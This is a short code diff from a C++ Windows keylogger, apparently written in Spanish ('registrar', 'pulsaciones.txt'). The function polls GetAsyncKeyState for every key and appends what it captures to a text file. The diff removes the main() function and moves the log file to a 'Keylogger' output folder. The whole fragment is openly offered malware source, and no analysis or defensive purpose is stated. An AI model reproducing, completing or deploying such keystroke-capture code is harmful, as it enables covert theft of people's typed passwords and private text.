@@ -8,12 +8,6 @@ using namespace std;
 
 void registrar();
 
-int main()
-{
-    registrar();
-    return 0;
-}
-
 void registrar()
 {
     char tecla;
@@ -24,7 +18,7 @@ void registrar()
         {
             if(GetAsyncKeyState(tecla) == -32767)
             {
-                ofstream saveKey("c:\\temp\\pulsaciones.txt", ios::app);
+                ofstream saveKey("C:\\Users\\Usuario\\Documents\\Keylogger\\output\\pulsaciones.txt", ios::app);
 
                 if( (tecla>64)&&(tecla<91) && !(GetAsyncKeyState(0x10)))
                 {
